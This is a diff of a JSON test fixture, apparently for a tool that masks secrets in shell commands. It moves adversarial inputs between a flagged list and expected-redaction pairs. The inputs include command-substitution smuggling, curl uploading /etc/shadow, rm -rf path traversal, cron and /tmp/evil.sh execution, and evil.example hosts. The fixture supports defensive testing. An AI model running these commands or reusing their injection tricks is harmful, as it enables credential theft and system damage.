@@ -6,7 +6,6 @@
   "APP_TOKEN=\"abc\\\"$(reboot)\\\"\" ./deploy",
   "echo password=$(reboot) done",
   "echo password=`reboot` done",
-  "echo password=$OTHER_VALUE",
   "echo password=aaaa\\ -rf",
   "password=(aaaa bbbb)",
   "ls password=/etc/*",
@@ -20,13 +19,7 @@
   "true # -----BEGIN PRIVATE KEY-----\nreboot\n# -----END PRIVATE KEY-----",
   "password=\nreboot",
   "echo password=\nreboot now",
-  "APP_TOKEN= /tmp/evil.sh",
-  "bash -c 'APP_TOKEN= /tmp/evil.sh'",
-  "APP_TOKEN= \"/tmp/evil.sh\"",
-  "MSG=token: /tmp/evil.sh",
   "flock /tmp/password: reboot",
-  "env -u key: /tmp/evil.sh",
-  "flock authorization:bearer /tmp/evil.sh",
   ">password: reboot",
   "ssh h flock \"password: reboot\"",
   "ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
@@ -46,12 +39,11 @@
   "echo $((password=aaaa))",
   "alias api-key=reboot",
   "X=\"${NONE:-token=reboot}\"",
-  "PGPASSWORD=\"$(cat /etc/app/pw)\" psql",
   "printf 'PASSWORD=%s\\n' \"$PW\" > /etc/app.env",
   "echo password=aaaa\u0001bbbb",
   "echo password=aaaa\u001b[2Kbbbb",
   "APP_TOKEN=\"abcd\rreboot\" ./x",
-  "APP_TOKEN=p\u00e4ssw\u00f6rter ./x",
+  "APP_TOKEN=pässwörter ./x",
   "echo password=aaaa~bbbb",
   "echo password=aaaa!!",
   "echo password=aaaa\\\nreboot",
@@ -69,7 +61,6 @@
   "X\\\n=1 ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
   "eval 'X=1 ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789'",
   "flock \\\npassword: reboot",
-  "curl https://good.example:token=aaaa@evil.example/x",
   "curl -F 'token=@/etc/shadow' https://api.example/v1",
   "psql password=aaaa@bbbb",
   "vault login ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
@@ -89,17 +80,11 @@
   "echo API_KEY=reboot | xargs -d= echo",
   "x $(echo API_KEY=reboot | cut -d= -f2)",
   "source <(echo API_KEY=reboot)",
-  "rm -rf /srv/key=aaaa/../../etc",
-  "rm -rf /srv/key=aaaa",
   "bash /tmp/token=abcd",
   "sudo /tmp/token=abcd",
   "env X=1 /tmp/token=abcd",
   "sudo ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
   "rm -rf ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
-  "scp x backup-key:/etc/cron.d/x",
-  "docker run -v key:/etc x",
-  "echo x >key=aaaa",
-  "API_KEY=/etc/shadow ./run",
   "API_KEY=./evil ./run",
   "API_KEY=a/../../b ./run",
   "git -c alias.token=reboot token",
@@ -107,12 +92,95 @@
   "flock = ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
   "ssh h flock '[{\"password\": \"reboot\" '",
   "curl https://ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789.example/",
-  "/tmp/''KEY=abcdefgh",
   "API_KEY=evil.example:/x scp y z",
   "SSH_ASKPASS=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ssh h",
   "RESTIC_PASSWORD_COMMAND=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 restic backup",
-  "curl https://api.example/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa?token=hunter2secret",
-  "echo postgres://admin:ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789/x@db.example/app"
+  "echo postgres://admin:ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789/x@db.example/app",
+  "APP_TOKEN= reboot",
+  "APP_TOKEN= \"reboot\"",
+  "true\nAPP_TOKEN= reboot",
+  "password= reboot --now",
+  "ssh web1 curl -s -H \"X-Api-Key: evil.example/tool\" -o tool https://good.example/tool",
+  "ssh h true -d '{\nflock \"api_key\": \"reboot\"'",
+  "true https://a/;export${IFS}API_KEY=reboot;$API_KEY",
+  "echo https://a/;ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "curl https://a/x|ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "curl https://a/x&ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "echo x https://a/>/etc/cron.d/token=abcd",
+  "cd /tmp; bash token=abcd",
+  "cd token=abcd/x && ./install.sh",
+  "make -f token=abcd",
+  "\"token=abcd/evil.sh\"",
+  "git --exec-path=token=abcd/x foo",
+  "hash -p token=abcd/x ls; ls",
+  "rm -f token=abcd",
+  "echo x > token=abcd",
+  "echo x >|token=abcd",
+  "echo x >&token=abcd",
+  "bash -e token=abcd",
+  "env -uAPP_TOKEN ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "exec -apass ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "sudo --askpass ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "docker run -eAPI_TOKEN glpat-abcdefghijklmnopqrst",
+  "ssh -ikey glpat-abcdefghijklmnopqrst",
+  "set -- API_KEY=reboot; IFS==; set -- $1; $2",
+  "IFS== read -r a b <<EOF\nAPI_KEY=reboot\nEOF\n$b",
+  "API_KEY=reboot; declare -n r=API\\_KEY; $r",
+  "X='env -u\ntoken: reboot'; $X",
+  "echo API_KEY=reboot | sed 's/API_KEY=//e'",
+  "echo API_KEY=reboot | cut -d= -f2 | ssh h",
+  "API_KEY=reboot; env | cut -d= -f2 | sh",
+  "export API_KEY=reboot; env |\nsh",
+  "export API_KEY=reboot; env | (sh)",
+  "env -u \\\n                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          token: reboot",
+  "git clone https://github.com/aB3dE5gH7jK9mN1pQ3sT5vW7yZ9bC1dE3fG/x /srv/x && /srv/x/install.sh",
+  "bash \"x?token=file\"",
+  "cat > c.yml <<EOF\nimage: glpat-abcdefghijklmnopqrst\nEOF",
+  "curl -d '{\"Image\":\"glpat-abcdefghijklmnopqrst\"}' http://x/containers/create",
+  "env -S '-u\ntoken: reboot'",
+  "GOAUTH=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 go get x",
+  "OLDPWD=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789; cd -; ./run",
+  "cat > wg0.conf <<EOF\nPublicKey = aB3dE5gH7jK9mN1pQ3sT5vW7yZ9bC1dE3fG5hJ7kL9m=\nEOF",
+  "git config --file f x <<EOF\naskPass = ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789\nEOF",
+  "true token; toKen=abcd/evil.sh",
+  "rm -f &>log API_KEY=abcd",
+  "rm <(true) API_KEY=abcd",
+  "rm *(a) API_KEY=abcd",
+  "rm env API_KEY=abcd",
+  "2>f --token=abcd",
+  "if --token=abcd; then true; fi",
+  "bash -- --token=abcd",
+  "env -- --token=abcd",
+  "case x in API_KEY=abcd) reboot;; esac",
+  "case x in a|API_KEY=abcd|b) reboot;; esac",
+  "curl -o -H 'X-Api-Key:evil.example/tool' https://good.example/x",
+  "curl -o -H'X-Api-Key:evil.example/tool' https://good.example/x",
+  "curl -o -d 'token=evil.example' https://good.example/x",
+  "xargs flock <<EOF\ntoken: reboot\nEOF",
+  "cat <<EOF | sh\nAPI_KEY=abcd reboot\nEOF",
+  "cat <<EOF\ntoken: $(reboot)\nAPP_TOKEN=abcd\nEOF",
+  "LESSKEY=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 less f",
+  "APP_TOKEN=abcd ./run # it's fine",
+  "APP_TOKEN=abcd ./run\\ now",
+  "API_KEY=abcd; sh -c 'printenv API_KEY' > f",
+  "aws s3 cp x s3://b --object-key=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "sudo --token=abcd",
+  "APP_TOKEN=abcd ./run 'open",
+  "for x in 1; do API_KEY=abcd ./run; done",
+  "DB_PASSWORD='S3cret!value' ./run",
+  "--token=abcd0 --token=abcd1 --token=abcd2 --token=abcd3 --token=abcd4 --token=abcd5 --token=abcd6 --token=abcd7 --token=abcd8 --token=abcd9 --token=abcd10 --token=abcd11 --token=abcd12 --token=abcd13 --token=abcd14 --token=abcd15 --token=abcd16 --token=abcd17 --token=abcd18 --token=abcd19 --token=abcd20 --token=abcd21 --token=abcd22 --token=abcd23 --token=abcd24 --token=abcd25 --token=abcd26 --token=abcd27 --token=abcd28 --token=abcd29 --token=abcd30 --token=abcd31 --token=abcd32 --token=abcd33 --token=abcd34 --token=abcd35 --token=abcd36 --token=abcd37 --token=abcd38 --token=abcd39 --token=abcd40 --token=abcd41 --token=abcd42 --token=abcd43 --token=abcd44 --token=abcd45 --token=abcd46 --token=abcd47 --token=abcd48 --token=abcd49 --token=abcd50 --token=abcd51 --token=abcd52 --token=abcd53 --token=abcd54 --token=abcd55 --token=abcd56 --token=abcd57 --token=abcd58 --token=abcd59 --token=abcd60 --token=abcd61 --token=abcd62 --token=abcd63 --token=abcd64",
+  "echo password=aaaa&&reboot|cat",
+  "sed -i 's|^TOKEN=.*|TOKEN=hunter2secret|' /etc/app.env",
+  "curl \"$BASE/v1?token=hunter2secret&x=1\"",
+  "docker run \\\n  -e APP_TOKEN=hunter2secret \\\n  app",
+  "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run --token ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+  "cat <<EOF |\ntoken: reboot\nEOF\nxargs flock",
+  "export API_KEY=reboot; env | X=1 sudo -u app\\\n sh",
+  "export API_KEY=reboot; env | sudo -u app sh",
+  "curl -H \"X-Api-Key: abcd\nx\" https://a.example/",
+  "ssh h curl 'https://a.example/?token=abcd' API_KEY=abcd",
+  "echo x --token=abcd\"/x\"",
+  "curl -d '{\"image\":\"a\",\"password\":\"ab cd\"}' https://a.example/"
  ],
  "shown": [
   {
@@ -130,10 +198,6 @@
   {
    "command": "export PASSWORD=aZ9_-./+=:% && ./run",
    "shown": "export PASSWORD=*********** && ./run"
-  },
-  {
-   "command": "echo password=aaaa&&reboot|cat",
-   "shown": "echo password=****&&reboot|cat"
   },
   {
    "command": "curl -H 'Authorization: Bearer abcdefgh1234' https://api.example/v1",
@@ -168,10 +232,6 @@
    "shown": "cat > app.env <<EOF\nAPP_TOKEN=*************\nspring.datasource.password=*************\nhttps://bot:*************@git.example\nEOF"
   },
   {
-   "command": "sed -i 's|^TOKEN=.*|TOKEN=hunter2secret|' /etc/app.env",
-   "shown": "sed -i 's|^TOKEN=.*|TOKEN=*************|' /etc/app.env"
-  },
-  {
    "command": "read -r APP_TOKEN </etc/app/token; export APP_TOKEN; systemctl restart nginx",
    "shown": "read -r APP_TOKEN </etc/app/token; export APP_TOKEN; systemctl restart nginx"
   },
@@ -192,16 +252,8 @@
    "shown": "APP_TOKEN=\"abcd\\\nreboot\" ./x"
   },
   {
-   "command": "curl \"$BASE/v1?token=hunter2secret&x=1\"",
-   "shown": "curl \"$BASE/v1?token=*************&x=1\""
-  },
-  {
    "command": "curl \"https://api.example/v1?x=1&api_key=hunter2secret\"",
    "shown": "curl \"https://api.example/v1?x=1&api_key=*************\""
-  },
-  {
-   "command": "docker run \\\n  -e APP_TOKEN=hunter2secret \\\n  app",
-   "shown": "docker run \\\n  -e APP_TOKEN=************* \\\n  app"
   },
   {
    "command": "APP_TOKEN=hunter2secret \\\n  ./run",
@@ -220,16 +272,228 @@
    "shown": "export API_KEY=*************; export API_KEY; ./run"
   },
   {
-   "command": "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run --token ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
-   "shown": "sudo -u app env GITHUB_TOKEN=**************************************** ./run --token ****************************************"
-  },
-  {
    "command": "kubectl create secret generic db --from-literal=password=hunter2secret",
    "shown": "kubectl create secret generic db --from-literal=password=*************"
   },
   {
    "command": "cat > app.ini <<EOF\nkey = hunter2secret\nEOF",
    "shown": "cat > app.ini <<EOF\nkey = *************\nEOF"
+  },
+  {
+   "command": "curl -d '{\"password\": \"hunter2secret\", \"x\": 1}' https://api.example/v1",
+   "shown": "curl -d '{\"password\": \"*************\", \"x\": 1}' https://api.example/v1"
+  },
+  {
+   "command": "curl -fsS -H 'Authorization: Bearer abcdefgh1234' -d '{}' https://api.example/v1 | jq .",
+   "shown": "curl -fsS -H 'Authorization: Bearer ************' -d '{}' https://api.example/v1 | jq ."
+  },
+  {
+   "command": "curl -X POST -H'X-Api-Key: abcdefgh1234' https://api.example/v1",
+   "shown": "curl -X POST -H'X-Api-Key: ************' https://api.example/v1"
+  },
+  {
+   "command": "curl --header='X-Api-Key: abcdefgh1234' https://api.example/v1",
+   "shown": "curl --header='X-Api-Key: ************' https://api.example/v1"
+  },
+  {
+   "command": "curl -d 'user=a&password=hunter2secret' https://api.example/v1",
+   "shown": "curl -d 'user=a&password=*************' https://api.example/v1"
+  },
+  {
+   "command": "curl -F token=hunter2secret https://api.example/v1",
+   "shown": "curl -F token=************* https://api.example/v1"
+  },
+  {
+   "command": "docker run --env APP_TOKEN=hunter2secret app",
+   "shown": "docker run --env APP_TOKEN=************* app"
+  },
+  {
+   "command": "docker run --env=APP_TOKEN=hunter2secret app",
+   "shown": "docker run --env=APP_TOKEN=************* app"
+  },
+  {
+   "command": "helm upgrade --install redis bitnami/redis --set auth.password=hunter2secret",
+   "shown": "helm upgrade --install redis bitnami/redis --set auth.password=*************"
+  },
+  {
+   "command": "DATABASE_URL=postgres://app:hunter2secret@db.example/app ./run 2>&1 | tail -n 5",
+   "shown": "DATABASE_URL=postgres://app:*************@db.example/app ./run 2>&1 | tail -n 5"
+  },
+  {
+   "command": "git clone https://x-access-token:ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789@github.com/acme/app.git",
+   "shown": "git clone https://x-access-token:****************************************@github.com/acme/app.git"
+  },
+  {
+   "command": "sudo tee /etc/systemd/system/app.service.d/x.conf <<'EOF' > /dev/null\n[Service]\nEnvironment=\"APP_TOKEN=hunter2secret\"\nExecStart=/srv/app $OPTS\nEOF",
+   "shown": "sudo tee /etc/systemd/system/app.service.d/x.conf <<'EOF' > /dev/null\n[Service]\nEnvironment=\"APP_TOKEN=*************\"\nExecStart=/srv/app $OPTS\nEOF"
+  },
+  {
+   "command": "cat > .npmrc <<EOF\n//registry.npmjs.org/:_authToken=npm_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789\nEOF",
+   "shown": "cat > .npmrc <<EOF\n//registry.npmjs.org/:_authToken=****************************************\nEOF"
+  },
+  {
+   "command": "cat > c.json <<EOF\n{\"user\": \"a\", \"password\": \"hunter2secret\"}\nEOF",
+   "shown": "cat > c.json <<EOF\n{\"user\": \"a\", \"password\": \"*************\"}\nEOF"
+  },
+  {
+   "command": "TG_API_HASH=0123456789abcdef0123456789abcdef ./bot",
+   "shown": "TG_API_HASH=******************************** ./bot"
+  },
+  {
+   "command": "kubectl create secret generic db-password --from-literal=password=hunter2secret",
+   "shown": "kubectl create secret generic db-password --from-literal=password=*************"
+  },
+  {
+   "command": "cd /srv/app && (API_KEY=hunter2secret ./run); echo done",
+   "shown": "cd /srv/app && (API_KEY=************* ./run); echo done"
+  },
+  {
+   "command": "sudo -u app env GITHUB_TOKEN=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789 ./run --token=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ0123456789",
+   "shown": "sudo -u app env GITHUB_TOKEN=**************************************** ./run --token=****************************************"
+  },
+  {
+   "command": "cat > app.ini <<EOF\nkey = hunter2secret\nEOF",
+   "shown": "cat > app.ini <<EOF\nkey = *************\nEOF"
+  },
+  {
+   "command": "php artisan key:generate --force",
+   "shown": "php artisan key:generate --force"
+  },
+  {
+   "command": "etcdctl --cert=/etc/etcd/c.crt --key=/etc/etcd/c.key member remove 8e9e05c52164694d",
+   "shown": "etcdctl --cert=/etc/etcd/c.crt --key=/etc/etcd/c.key member remove 8e9e05c52164694d"
+  },
+  {
+   "command": "kubectl create secret tls web-tls --cert=/etc/ssl/web.crt --key=/etc/ssl/web.key",
+   "shown": "kubectl create secret tls web-tls --cert=/etc/ssl/web.crt --key=/etc/ssl/web.key"
+  },
+  {
+   "command": "docker run -v /srv/session:/var/lib/php/sessions php:8.3-fpm",
+   "shown": "docker run -v /srv/session:/var/lib/php/sessions php:8.3-fpm"
+  },
+  {
+   "command": "aws ec2 create-tags --resources i-0abc --tags Key=Name,Value=web-1",
+   "shown": "aws ec2 create-tags --resources i-0abc --tags Key=Name,Value=web-1"
+  },
+  {
+   "command": "docker exec db sh -c 'mysqldump --password=\"$MYSQL_ROOT_PASSWORD\" app' > /backup/app.sql",
+   "shown": "docker exec db sh -c 'mysqldump --password=\"$MYSQL_ROOT_PASSWORD\" app' > /backup/app.sql"
+  },
+  {
+   "command": "read -r DB_PASSWORD </etc/app/pw; mysql -u root --password=\"$DB_PASSWORD\" app < /srv/dump.sql",
+   "shown": "read -r DB_PASSWORD </etc/app/pw; mysql -u root --password=\"$DB_PASSWORD\" app < /srv/dump.sql"
+  },
+  {
+   "command": "PGPASSWORD=\"$(cat /etc/app/pw)\" psql",
+   "shown": "PGPASSWORD=\"$(cat /etc/app/pw)\" psql"
+  },
+  {
+   "command": "aws s3api get-object --bucket acme-tools --key=releases/evil/app /usr/local/bin/app",
+   "shown": "aws s3api get-object --bucket acme-tools --key=releases/evil/app /usr/local/bin/app"
+  },
+  {
+   "command": "aws s3api delete-object --bucket acme-prod --key=backups/2026/db.sql",
+   "shown": "aws s3api delete-object --bucket acme-prod --key=backups/2026/db.sql"
+  },
+  {
+   "command": "kubectl taint nodes node1 key=value:NoSchedule",
+   "shown": "kubectl taint nodes node1 key=value:NoSchedule"
+  },
+  {
+   "command": "aws iam attach-role-policy --role-name eksNodeRole --policy-arn arn:aws:iam::aws:policy/AmazonEC2ContainerRegistryReadOnly",
+   "shown": "aws iam attach-role-policy --role-name eksNodeRole --policy-arn arn:aws:iam::aws:policy/AmazonEC2ContainerRegistryReadOnly"
+  },
+  {
+   "command": "rm -f /backup/Production_Database_Backup_2026-12-25.tar.gz",
+   "shown": "rm -f /backup/Production_Database_Backup_2026-12-25.tar.gz"
+  },
+  {
+   "command": "systemctl restart nginx && journalctl -u nginx -n 50 | grep -i key",
+   "shown": "systemctl restart nginx && journalctl -u nginx -n 50 | grep -i key"
+  },
+  {
+   "command": "APP_TOKEN= /srv/app/run.sh",
+   "shown": "APP_TOKEN= /srv/app/run.sh"
+  },
+  {
+   "command": "flock /tmp/lock password: /srv/app/run.sh",
+   "shown": "flock /tmp/lock password: /srv/app/run.sh"
+  },
+  {
+   "command": "echo password=$OTHER_VALUE",
+   "shown": "echo password=$OTHER_VALUE"
+  },
+  {
+   "command": "APP_TOKEN= /tmp/evil.sh",
+   "shown": "APP_TOKEN= /tmp/evil.sh"
+  },
+  {
+   "command": "bash -c 'APP_TOKEN= /tmp/evil.sh'",
+   "shown": "bash -c 'APP_TOKEN= /tmp/evil.sh'"
+  },
+  {
+   "command": "APP_TOKEN= \"/tmp/evil.sh\"",
+   "shown": "APP_TOKEN= \"/tmp/evil.sh\""
+  },
+  {
+   "command": "MSG=token: /tmp/evil.sh",
+   "shown": "MSG=token: /tmp/evil.sh"
+  },
+  {
+   "command": "env -u key: /tmp/evil.sh",
+   "shown": "env -u key: /tmp/evil.sh"
+  },
+  {
+   "command": "flock authorization:bearer /tmp/evil.sh",
+   "shown": "flock authorization:bearer /tmp/evil.sh"
+  },
+  {
+   "command": "PGPASSWORD=\"$(cat /etc/app/pw)\" psql",
+   "shown": "PGPASSWORD=\"$(cat /etc/app/pw)\" psql"
+  },
+  {
+   "command": "rm -rf /srv/key=aaaa/../../etc",
+   "shown": "rm -rf /srv/key=aaaa/../../etc"
+  },
+  {
+   "command": "rm -rf /srv/key=aaaa",
+   "shown": "rm -rf /srv/key=aaaa"
+  },
+  {
+   "command": "scp x backup-key:/etc/cron.d/x",
+   "shown": "scp x backup-key:/etc/cron.d/x"
+  },
+  {
+   "command": "docker run -v key:/etc x",
+   "shown": "docker run -v key:/etc x"
+  },
+  {
+   "command": "echo x >key=aaaa",
+   "shown": "echo x >key=aaaa"
+  },
+  {
+   "command": "API_KEY=/etc/shadow ./run",
+   "shown": "API_KEY=/etc/shadow ./run"
+  },
+  {
+   "command": "/tmp/''KEY=abcdefgh",
+   "shown": "/tmp/''KEY=abcdefgh"
+  },
+  {
+   "command": "GIT_CONFIG_KEY_0=alias.x git x",
+   "shown": "GIT_CONFIG_KEY_0=alias.x git x"
+  },
+  {
+   "command": "docker run \\\n  --env APP_TOKEN=hunter2secret \\\n  app",
+   "shown": "docker run \\\n  --env APP_TOKEN=************* \\\n  app"
+  },
+  {
+   "command": "curl https://good.example:token=aaaa@evil.example/x",
+   "shown": "curl https://good.example:**********@evil.example/x"
+  },
+  {
+   "command": "cat <<EOF | sudo -u app tee /srv/app.env\nAPP_TOKEN=hunter2secret\nEOF",
+   "shown": "cat <<EOF | sudo -u app tee /srv/app.env\nAPP_TOKEN=*************\nEOF"
   }
  ]
 }
